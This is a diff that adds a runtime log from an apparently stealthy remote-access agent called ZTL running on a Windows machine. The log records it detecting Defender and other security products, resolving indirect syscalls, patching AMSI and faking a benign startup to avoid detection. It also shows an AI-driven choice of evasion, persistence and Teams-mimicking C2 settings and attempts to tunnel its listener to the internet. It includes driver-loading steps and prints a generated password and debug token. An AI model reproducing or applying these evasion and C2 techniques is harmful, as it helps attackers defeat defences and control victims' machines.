@@ -1,0 +1,277 @@
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard] ══════════════════════════════════════════
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard]  ZTL Kernel Activation — Windows/X86_64
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard] ══════════════════════════════════════════
+[2026-07-31T13:12:45Z INFO  ztl::stealth::edr_checker] [EDR] Scanning for security products...
+[2026-07-31T13:12:45Z DEBUG ztl_ai::agent::driver] [kernel-driver] not loaded — userland fallback active
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::edr_checker] [EDR] Checking running processes...
+[2026-07-31T13:12:45Z WARN  ztl::stealth::edr_checker] [EDR] Detected process: MpDefenderCoreService.exe (signature: defender)
+[2026-07-31T13:12:45Z WARN  ztl::stealth::edr_checker] [EDR] Detected process: MsMpEng.exe (signature: msmpeng)
+[2026-07-31T13:12:45Z WARN  ztl::stealth::edr_checker] [EDR] Detected process: SecurityHealthService.exe (signature: securityhealthservice)
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::edr_checker] [EDR] Checking Windows services...
+[2026-07-31T13:12:45Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: Norton Antivirus (signature: antivirus)
+[2026-07-31T13:12:45Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: SecurityHealthService (signature: securityhealthservice)
+[2026-07-31T13:12:45Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: webthreatdefsvc (signature: threat)
+[2026-07-31T13:12:45Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: webthreatdefusersvc_2b3155 (signature: threat)
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::edr_checker] [EDR] Scanning Program Files directories...
+[2026-07-31T13:12:45Z WARN  ztl::stealth::edr_checker] [EDR] Detected directory: Windows Defender in C:\Program Files
+[2026-07-31T13:12:45Z INFO  ztl::stealth::edr_checker] [EDR] Scan complete: 8 products detected, threat level: Critical
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard] EDR: Windows Defender / MDATP
+[2026-07-31T13:12:45Z WARN  ztl::kernel::vanguard] [vanguard] Kernel driver not loaded — userland-only
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard] To enable kernel mode on Windows:
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard]   1. Sign ZtlDriver.sys (EV cert or test-sign + bcdedit)
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard]   2. sc create ZtlDriver type=kernel start=demand binPath=<path>
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard]   3. sc start ZtlDriver
+[2026-07-31T13:12:45Z INFO  ztl::stealth::indirect_syscall] [Syscalls] Initializing indirect syscall manager...
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] ntdll base: 0x7FFC0BD40000
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtAllocateVirtualMemory -> SSN: 0x18, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtWriteVirtualMemory -> SSN: 0x3A, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtProtectVirtualMemory -> SSN: 0x50, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtFreeVirtualMemory -> SSN: 0x1E, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtReadVirtualMemory -> SSN: 0x3F, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtMapViewOfSection -> SSN: 0x28, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtUnmapViewOfSection -> SSN: 0x2A, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtCreateThreadEx -> SSN: 0xC9, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtOpenProcess -> SSN: 0x26, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtOpenThread -> SSN: 0x139, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtTerminateProcess -> SSN: 0x2C, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtSuspendThread -> SSN: 0x1CF, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtResumeThread -> SSN: 0x52, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtGetContextThread -> SSN: 0xFB, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtSetContextThread -> SSN: 0x19A, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtClose -> SSN: 0xF, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtWaitForSingleObject -> SSN: 0x4, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtQuerySystemInformation -> SSN: 0x36, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtDelayExecution -> SSN: 0x34, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtQueryInformationProcess -> SSN: 0x19, Hooked: false
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::indirect_syscall] [Syscalls] NtCreateSection -> SSN: 0x4A, Hooked: false
+[2026-07-31T13:12:45Z INFO  ztl::stealth::indirect_syscall] [Syscalls]  Resolved 21 syscalls
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard] ✓ x86_64 Halo's Gate ready (indirect syscalls)
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::amsi_bypass] [AMSI] HWBP failed (AmsiNotLoaded), falling back to NtProtect patch
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard] ✓ AMSI: userland bypass initialized
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard] Sentinel started — re-checking every 60s
+[2026-07-31T13:12:45Z INFO  ztl::stealth::isolation_detector] [isolation] Detector started (edr_vendor=1)
+[2026-07-31T13:12:45Z INFO  ztl::kernel::vanguard] [vanguard] ✓ Userland-only mode active
+[2026-07-31T13:12:45Z INFO  ztl::stealth::watchdog] [Watchdog]  Started — heartbeat=true, xor=true
+[2026-07-31T13:12:45Z INFO  ztl] [main] Userland mode: kernel driver not loaded (all stealth runs in ring-3)
+[2026-07-31T13:12:45Z INFO  ztl::stealth::behavioral_camouflage] Initializing behavioral camouflage system...
+[2026-07-31T13:12:45Z INFO  ztl::stealth::behavioral_camouflage] Performing legitimate application startup...
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::behavioral_camouflage] Loading application configuration...
+[2026-07-31T13:12:45Z DEBUG ztl::stealth::behavioral_camouflage] Processing config file: app.ini
+[2026-07-31T13:12:46Z DEBUG ztl::stealth::behavioral_camouflage] Processing config file: settings.conf
+[2026-07-31T13:12:46Z DEBUG ztl::stealth::behavioral_camouflage] Processing config file: user.cfg
+[2026-07-31T13:12:47Z DEBUG ztl::stealth::behavioral_camouflage] Processing config file: network.ini
+[2026-07-31T13:12:47Z DEBUG ztl::stealth::behavioral_camouflage] Performing system compatibility checks...
+[2026-07-31T13:12:47Z DEBUG ztl::stealth::behavioral_camouflage] Compatibility check 1/3
+[2026-07-31T13:12:48Z DEBUG ztl::stealth::behavioral_camouflage] Compatibility check 2/3
+[2026-07-31T13:12:48Z DEBUG ztl::stealth::behavioral_camouflage] Compatibility check 3/3
+[2026-07-31T13:12:49Z DEBUG ztl::stealth::behavioral_camouflage] Loading user preferences...
+[2026-07-31T13:12:49Z DEBUG ztl::stealth::behavioral_camouflage] Verifying network connectivity...
+[2026-07-31T13:12:49Z DEBUG ztl::stealth::behavioral_camouflage] Testing connectivity to google.com
+[2026-07-31T13:12:50Z DEBUG ztl::stealth::watchdog] [Watchdog]  Agent alive
+[2026-07-31T13:12:51Z DEBUG ztl::stealth::behavioral_camouflage] Testing connectivity to microsoft.com
+[2026-07-31T13:12:52Z DEBUG ztl::stealth::isolation_detector] [isolation] baseline connectivity: false
+[2026-07-31T13:12:53Z DEBUG ztl::stealth::behavioral_camouflage] Testing connectivity to github.com
+[2026-07-31T13:12:54Z INFO  ztl::stealth::behavioral_camouflage] Legitimate startup sequence completed
+[2026-07-31T13:12:54Z INFO  ztl::stealth::behavioral_camouflage] Behavioral camouflage system initialized
+[2026-07-31T13:12:54Z INFO  ztl::stealth::evasion_controller] [evasion] Initializing — probing environment via AI bridge...
+[2026-07-31T13:12:55Z DEBUG ztl::stealth::sandbox_check] [SANDBOX] Environment appears normal (confidence: 0%)
+[2026-07-31T13:12:55Z INFO  ztl::stealth::edr_checker] [EDR] Scanning for security products...
+[2026-07-31T13:12:55Z DEBUG ztl::stealth::edr_checker] [EDR] Checking running processes...
+[2026-07-31T13:12:55Z WARN  ztl::stealth::edr_checker] [EDR] Detected process: MpDefenderCoreService.exe (signature: defender)
+[2026-07-31T13:12:55Z WARN  ztl::stealth::edr_checker] [EDR] Detected process: MsMpEng.exe (signature: msmpeng)
+[2026-07-31T13:12:55Z WARN  ztl::stealth::edr_checker] [EDR] Detected process: SecurityHealthService.exe (signature: securityhealthservice)
+[2026-07-31T13:12:55Z DEBUG ztl::stealth::edr_checker] [EDR] Checking Windows services...
+[2026-07-31T13:12:55Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: Norton Antivirus (signature: antivirus)
+[2026-07-31T13:12:55Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: SecurityHealthService (signature: securityhealthservice)
+[2026-07-31T13:12:55Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: webthreatdefsvc (signature: threat)
+[2026-07-31T13:12:55Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: webthreatdefusersvc_2b3155 (signature: threat)
+[2026-07-31T13:12:55Z DEBUG ztl::stealth::edr_checker] [EDR] Scanning Program Files directories...
+[2026-07-31T13:12:55Z WARN  ztl::stealth::edr_checker] [EDR] Detected directory: Windows Defender in C:\Program Files
+[2026-07-31T13:12:55Z INFO  ztl::stealth::edr_checker] [EDR] Scan complete: 8 products detected, threat level: Critical
+[2026-07-31T13:12:55Z DEBUG ztl::stealth::sandbox_check] [SANDBOX] Environment appears normal (confidence: 0%)
+[2026-07-31T13:12:55Z DEBUG ztl_ai::ai::feedback] [feedback] loaded 0 outcome records
+[2026-07-31T13:12:55Z DEBUG ztl_ai::ai::inference] [gbdt] decompressed 304249 → 1321636 bytes (4.3x)
+[2026-07-31T13:12:55Z INFO  ztl_ai::ai] [ai] caught=false primary=interpreter_bash (p=0.05) persist=launchd_agent sandbox=ProceedNormal c2=teams_mimic
+[2026-07-31T13:12:55Z INFO  ztl::ai_bridge::inner] [ai-bridge] conf=0.952 evasion=interpreter_bash sandbox=ProceedNormal c2=teams_mimic sleep=30000ms kernel=ring-3
+[2026-07-31T13:12:55Z INFO  ztl::stealth::evasion_controller] [evasion] AI decision: conf=0.952 primary=interpreter_bash sandbox=ProceedNormal c2=teams_mimic sleep=30000ms
+[2026-07-31T13:12:55Z DEBUG ztl::stealth::evasion_controller] [evasion] AI sleep: 35880ms (base=30000ms jitter=35%)
+[2026-07-31T13:12:55Z DEBUG ztl::stealth::watchdog] [Watchdog]  Agent alive
+[2026-07-31T13:13:00Z INFO  ztl::stealth::av_evasion] Initializing application services...
+[2026-07-31T13:13:00Z DEBUG ztl::stealth::av_evasion] Loading application configuration...
+[2026-07-31T13:13:00Z DEBUG ztl::stealth::av_evasion] Processing configuration file: app.conf
+[2026-07-31T13:13:00Z DEBUG ztl::stealth::watchdog] [Watchdog]  Agent alive
+[2026-07-31T13:13:01Z DEBUG ztl::stealth::av_evasion] Processing configuration file: user.settings
+[2026-07-31T13:13:01Z DEBUG ztl::stealth::av_evasion] Processing configuration file: network.cfg
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Configuration loading completed
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Validating system dependencies...
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Checking dependency: Microsoft Visual C++ Redistributable
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Checking dependency: Windows Runtime Libraries
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Checking dependency: Network Service Components
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Checking dependency: Security Provider Interface
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Dependency validation completed
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Allocating system resources...
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Allocated buffer 1 (3298 bytes)
+[2026-07-31T13:13:02Z DEBUG ztl::stealth::av_evasion] Allocated buffer 2 (3843 bytes)
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Allocated buffer 3 (2369 bytes)
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Allocated buffer 4 (3015 bytes)
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Allocated buffer 5 (2068 bytes)
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Resource allocation completed
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Performing environment validation...
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Environment validation result: true
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Executing initialization sequence...
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Logging system initialized
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Network components initialized
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Security context initialized
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::av_evasion] Initialization sequence completed successfully
+[2026-07-31T13:13:03Z INFO  ztl::stealth::av_evasion] Application services initialized successfully
+[2026-07-31T13:13:03Z INFO  ztl::stealth::evasion_controller] [evasion] Systems initialized.
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::sandbox_check] [SANDBOX] Environment appears normal (confidence: 0%)
+[2026-07-31T13:13:03Z INFO  ztl::stealth::edr_checker] [EDR] Scanning for security products...
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::edr_checker] [EDR] Checking running processes...
+[2026-07-31T13:13:03Z WARN  ztl::stealth::edr_checker] [EDR] Detected process: MpDefenderCoreService.exe (signature: defender)
+[2026-07-31T13:13:03Z WARN  ztl::stealth::edr_checker] [EDR] Detected process: MsMpEng.exe (signature: msmpeng)
+[2026-07-31T13:13:03Z WARN  ztl::stealth::edr_checker] [EDR] Detected process: SecurityHealthService.exe (signature: securityhealthservice)
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::edr_checker] [EDR] Checking Windows services...
+[2026-07-31T13:13:03Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: Norton Antivirus (signature: antivirus)
+[2026-07-31T13:13:03Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: SecurityHealthService (signature: securityhealthservice)
+[2026-07-31T13:13:03Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: webthreatdefsvc (signature: threat)
+[2026-07-31T13:13:03Z WARN  ztl::stealth::edr_checker] [EDR] Detected service: webthreatdefusersvc_2b3155 (signature: threat)
+[2026-07-31T13:13:03Z DEBUG ztl::stealth::edr_checker] [EDR] Scanning Program Files directories...
+[2026-07-31T13:13:03Z WARN  ztl::stealth::edr_checker] [EDR] Detected directory: Windows Defender in C:\Program Files
+[2026-07-31T13:13:03Z INFO  ztl::stealth::edr_checker] [EDR] Scan complete: 8 products detected, threat level: Critical
+[2026-07-31T13:13:04Z DEBUG ztl::stealth::sandbox_check] [SANDBOX] Environment appears normal (confidence: 0%)
+[2026-07-31T13:13:04Z INFO  ztl_ai::ai] [ai] caught=false primary=interpreter_bash (p=0.05) persist=launchd_agent sandbox=ProceedNormal c2=teams_mimic
+[2026-07-31T13:13:04Z INFO  ztl::ai_bridge::inner] [ai-bridge] conf=0.952 evasion=interpreter_bash sandbox=ProceedNormal c2=teams_mimic sleep=30000ms kernel=ring-3
+[2026-07-31T13:13:04Z INFO  ztl] [ai] Evasion: interpreter_bash | C2: teams_mimic | Sleep: 30000ms
+[2026-07-31T13:13:04Z INFO  ztl::security::authentication] [AUTH] Auto-generated password saved to "C:\\Users\\karth\\AppData\\Roaming\\ztl\\auth.key"
+
+╔══════════════════════════════════════════════════════════════╗
+║  ZTL FIRST-RUN: AUTO-GENERATED PASSWORD                      ║
+║                                                              ║
+║  Password: 80ff2a675b11caa26f95d304c6750bdb2b1937cf3ba1a33bb820ea8821aa65ed  ║
+║                                                              ║
+║  Saved to: ~/.ztl/auth.key (auto-loaded on next start)       ║
+║  Override: export ZTL_PASSWORD="your_password"               ║
+╚══════════════════════════════════════════════════════════════╝
+
+[2026-07-31T13:13:04Z INFO  ztl::security::authentication] [AUTH] Password configured. Length: 64 chars.
+[2026-07-31T13:13:04Z INFO  ztl::network::port_manager] Using preferred port: 8082
+[2026-07-31T13:13:04Z INFO  ztl]  Allocated dynamic port: 8082
+[2026-07-31T13:13:04Z DEBUG ztl] [DEBUG] Emergency token: chqoltszb6cMsovgvZx1Ei1BpO1lu1vv (debug build only)
+
+┌─────────────────────────────────────────────────┐
+│  ZTL FIRST-RUN SETUP                            │
+│  Open in browser: http://127.0.0.1:8082/setup  │
+│  Scan QR with ZTL Commander to pair             │
+└─────────────────────────────────────────────────┘
+
+[2026-07-31T13:13:04Z INFO  ztl] [SETUP] Not paired — QR available at http://127.0.0.1:8082/setup
+[2026-07-31T13:13:04Z INFO  ztl::messager] MessengerState: loaded 0 invites, 0 conversations from disk
+[2026-07-31T13:13:04Z INFO  ztl::core::resource_guard] [RESOURCE] Applying startup optimizations...
+[2026-07-31T13:13:04Z INFO  ztl::core::resource_guard] [RESOURCE] Startup mode: NORMAL
+[2026-07-31T13:13:04Z INFO  ztl] [RESOURCE] Guardian started in NORMAL mode
+[2026-07-31T13:13:04Z INFO  ztl] [BACKUP] Scheduler disabled (set ZTL_BACKUP_PEER to enable)
+[2026-07-31T13:13:04Z INFO  ztl] [DEADMAN] Switch disabled (set ZTL_DEADMAN_PEER to enable)
+[2026-07-31T13:13:04Z INFO  ztl] Service on 0.0.0.0:8082
+[2026-07-31T13:13:04Z INFO  actix_server::builder] starting 12 workers
+[2026-07-31T13:13:04Z INFO  actix_server::server] Actix runtime found; starting in Actix runtime
+[2026-07-31T13:13:04Z INFO  actix_server::server] starting service: "actix-web-service-0.0.0.0:8082", workers: 12, listening on: 0.0.0.0:8082
+[2026-07-31T13:13:04Z INFO  ztl]  Stealth operations scheduled (staged, sandbox-gated)
+[2026-07-31T13:13:04Z INFO  ztl]    Phase 1: Waiting 68s before environment check...
+[2026-07-31T13:13:04Z INFO  ztl::core::resource_guard] [RESOURCE] Monitor started — auto mode (check every 30s)
+[2026-07-31T13:13:05Z DEBUG ztl::stealth::watchdog] [Watchdog]  Agent alive
+[2026-07-31T13:13:08Z INFO  ztl::network::tunnel_manager] Attempting tunnel via ngrok
+[2026-07-31T13:13:08Z INFO  ztl::network::tunnel_manager] Creating tunnel for port 8082
+[2026-07-31T13:13:08Z WARN  ztl::network::tunnel_manager]  ngrok failed: Ngrok not enabled (requires legacy-c2 feature)
+[2026-07-31T13:13:08Z INFO  ztl::network::tunnel_manager] Attempting tunnel via cloudflared
+[2026-07-31T13:13:08Z WARN  ztl::network::tunnel_manager]  cloudflared failed: program not found
+[2026-07-31T13:13:08Z INFO  ztl::network::tunnel_manager] Attempting tunnel via localtunnel
+[2026-07-31T13:13:08Z INFO  ztl::network::tunnel_manager] Creating localtunnel tunnel for port 8082
+[2026-07-31T13:13:08Z WARN  ztl::network::tunnel_manager]  localtunnel failed: program not found
+[2026-07-31T13:13:08Z INFO  ztl::network::tunnel_manager] Attempting tunnel via serveo
+[2026-07-31T13:13:08Z INFO  ztl::network::tunnel_manager] Creating serveo SSH tunnel for port 8082
+[2026-07-31T13:13:10Z DEBUG ztl::stealth::watchdog] [Watchdog]  Agent alive
+[2026-07-31T13:13:11Z WARN  ztl::network::tunnel_manager]  serveo failed: Failed to extract serveo URL (timeout or no URL in output)
+[2026-07-31T13:13:11Z ERROR ztl::network::tunnel_manager] All tunnel providers failed
+[2026-07-31T13:13:11Z ERROR ztl]  All tunnel providers failed: Failed to extract serveo URL (timeout or no URL in output)
+[2026-07-31T13:13:11Z ERROR ztl]    Server running on local port only: 8082
+[2026-07-31T13:13:11Z INFO  ztl::network::connectivity_monitor] Starting connectivity monitoring with improved reliability...
+[2026-07-31T13:13:11Z INFO  ztl::network::connectivity_monitor] Check interval: 30s, Failure threshold: 2
+[2026-07-31T13:13:11Z INFO  ztl::network::connectivity_monitor] Performing connectivity check (failures: 0)
+[2026-07-31T13:13:11Z INFO  ztl::network::connectivity_monitor] Testing 3 endpoints for connectivity...
+[2026-07-31T13:13:11Z DEBUG reqwest::connect] starting new connection: https://www.google.com/
+[2026-07-31T13:13:11Z DEBUG reqwest::connect] starting new connection: https://api.github.com/
+[2026-07-31T13:13:11Z DEBUG hyper::client::connect::dns] resolving host="www.google.com"
+[2026-07-31T13:13:11Z DEBUG reqwest::connect] starting new connection: https://httpbin.org/
+[2026-07-31T13:13:11Z DEBUG hyper::client::connect::dns] resolving host="api.github.com"
+[2026-07-31T13:13:11Z DEBUG hyper::client::connect::dns] resolving host="httpbin.org"
+[2026-07-31T13:13:11Z DEBUG hyper::client::connect::http] connecting to 20.207.73.85:443
+[2026-07-31T13:13:11Z DEBUG hyper::client::connect::http] connecting to 44.223.211.218:443
+[2026-07-31T13:13:11Z DEBUG hyper::client::connect::http] connecting to 142.251.154.119:443
+[2026-07-31T13:13:12Z DEBUG hyper::client::connect::http] connected to 142.251.154.119:443
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] No cached session for DnsName("www.google.com")
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] Not resuming any session
+[2026-07-31T13:13:12Z DEBUG hyper::client::connect::http] connected to 20.207.73.85:443
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] No cached session for DnsName("api.github.com")
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] Not resuming any session
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] Using ciphersuite TLS13_AES_256_GCM_SHA384
+[2026-07-31T13:13:12Z DEBUG rustls::client::tls13] Not resuming
+[2026-07-31T13:13:12Z DEBUG rustls::client::tls13] TLS1.3 encrypted extensions: [Protocols([ProtocolName(6832)])]
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] ALPN protocol is Some(b"h2")
+[2026-07-31T13:13:12Z DEBUG h2::client] binding client connection
+[2026-07-31T13:13:12Z DEBUG h2::client] client connection bound
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_write] send frame=Settings { flags: (0x0), enable_push: 0, initial_window_size: 2097152, max_frame_size: 16384 }
+[2026-07-31T13:13:12Z DEBUG h2::proto::connection] Connection; peer=Client
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_write] send frame=WindowUpdate { stream_id: StreamId(0), size_increment: 5177345 }
+[2026-07-31T13:13:12Z DEBUG hyper::client::pool] pooling idle connection for ("https", www.google.com)
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_write] send frame=Headers { stream_id: StreamId(1), flags: (0x5: END_HEADERS | END_STREAM) }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_read] received frame=Settings { flags: (0x0), max_concurrent_streams: 100, initial_window_size: 1048576, max_header_list_size: 65536 }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_write] send frame=Settings { flags: (0x1: ACK) }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_read] received frame=WindowUpdate { stream_id: StreamId(0), size_increment: 983041 }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_read] received frame=Settings { flags: (0x1: ACK) }
+[2026-07-31T13:13:12Z DEBUG h2::proto::settings] received settings ACK; applying Settings { flags: (0x0), enable_push: 0, initial_window_size: 2097152, max_frame_size: 16384 }
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] Using ciphersuite TLS13_AES_128_GCM_SHA256
+[2026-07-31T13:13:12Z DEBUG rustls::client::tls13] Not resuming
+[2026-07-31T13:13:12Z DEBUG rustls::client::tls13] TLS1.3 encrypted extensions: [ServerNameAck, Protocols([ProtocolName(6832)])]
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] ALPN protocol is Some(b"h2")
+[2026-07-31T13:13:12Z DEBUG h2::client] binding client connection
+[2026-07-31T13:13:12Z DEBUG h2::client] client connection bound
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_write] send frame=Settings { flags: (0x0), enable_push: 0, initial_window_size: 2097152, max_frame_size: 16384 }
+[2026-07-31T13:13:12Z DEBUG h2::proto::connection] Connection; peer=Client
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_write] send frame=WindowUpdate { stream_id: StreamId(0), size_increment: 5177345 }
+[2026-07-31T13:13:12Z DEBUG hyper::client::pool] pooling idle connection for ("https", api.github.com)
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_write] send frame=Headers { stream_id: StreamId(1), flags: (0x5: END_HEADERS | END_STREAM) }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_read] received frame=Settings { flags: (0x0), max_concurrent_streams: 100, initial_window_size: 67108864, max_frame_size: 68608, enable_connect_protocol: 1 }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_write] send frame=Settings { flags: (0x1: ACK) }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_read] received frame=Settings { flags: (0x1: ACK) }
+[2026-07-31T13:13:12Z DEBUG h2::proto::settings] received settings ACK; applying Settings { flags: (0x0), enable_push: 0, initial_window_size: 2097152, max_frame_size: 16384 }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_read] received frame=Headers { stream_id: StreamId(1), flags: (0x4: END_HEADERS) }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_read] received frame=Data { stream_id: StreamId(1), flags: (0x1: END_STREAM) }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_read] received frame=Headers { stream_id: StreamId(1), flags: (0x4: END_HEADERS) }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_read] received frame=Data { stream_id: StreamId(1) }
+[2026-07-31T13:13:12Z DEBUG h2::codec::framed_write] send frame=Reset { stream_id: StreamId(1), error_code: CANCEL }
+[2026-07-31T13:13:12Z DEBUG hyper::client::connect::http] connected to 44.223.211.218:443
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] No cached session for DnsName("httpbin.org")
+[2026-07-31T13:13:12Z DEBUG rustls::client::hs] Not resuming any session
+[2026-07-31T13:13:13Z DEBUG rustls::client::hs] ALPN protocol is Some(b"h2")
+[2026-07-31T13:13:13Z DEBUG rustls::client::hs] Using ciphersuite TLS_ECDHE_RSA_WITH_AES_128_GCM_SHA256
+[2026-07-31T13:13:13Z DEBUG rustls::client::tls12::server_hello] Server supports tickets
+[2026-07-31T13:13:13Z DEBUG rustls::client::tls12] ECDHE curve is ECParameters { curve_type: NamedCurve, named_group: secp256r1 }
+[2026-07-31T13:13:13Z DEBUG rustls::client::tls12] Server DNS name is DnsName("httpbin.org")
+[2026-07-31T13:13:13Z DEBUG h2::client] binding client connection
+[2026-07-31T13:13:13Z DEBUG h2::client] client connection bound
+[2026-07-31T13:13:13Z DEBUG h2::codec::framed_write] send frame=Settings { flags: (0x0), enable_push: 0, initial_window_size: 2097152, max_frame_size: 16384 }
+[2026-07-31T13:13:13Z DEBUG h2::proto::connection] Connection; peer=Client
+[2026-07-31T13:13:13Z DEBUG h2::codec::framed_write] send frame=WindowUpdate { stream_id: StreamId(0), size_increment: 5177345 }
+[2026-07-31T13:13:13Z DEBUG hyper::client::pool] pooling idle connection for ("https", httpbin.org)
+[2026-07-31T13:13:13Z DEBUG h2::codec::framed_write] send frame=Headers { stream_id: StreamId(1), flags: (0x5: END_HEADERS | END_STREAM) }
+[2026-07-31T13:13:13Z DEBUG h2::codec::framed_read] received frame=Settings { flags: (0x0), max_concurrent_streams: 128, initial_window_size: 65536, max_frame_size: 16777215 }
+[2026-07-31T13:13:13Z DEBUG h2::codec::framed_write] send frame=Settings { flags: (0x1: ACK) }
+[2026-07-31T13:13:13Z DEBUG h2::codec::framed_read] received frame=WindowUpdate { stream_id: StreamId(0), size_increment: 2147418112 }
+[2026-07-31T13:13:13Z DEBUG h2::codec::framed_read] received frame=Settings { flags: (0x1: ACK) }
+[2026-07-31T13:13:13Z DEBUG h2::proto::settings] received settings ACK; applying Settings { flags: (0x0), enable_push: 0, initial_window_size: 2097152, max_frame_size: 16384 }
+[2026-07-31T13:13:13Z DEBUG h2::codec::framed_read] received frame=Headers { stream_id: StreamId(1), flags: (0x4: END_HEADERS) }
+[2026-07-31T13:13:13Z DEBUG h2::codec::framed_read] received frame=Data { stream_id: StreamId(1), flags: (0x1: END_STREAM) }
